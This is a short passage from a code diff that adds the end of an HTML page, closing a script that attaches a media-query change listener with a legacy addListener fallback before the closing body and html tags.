+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
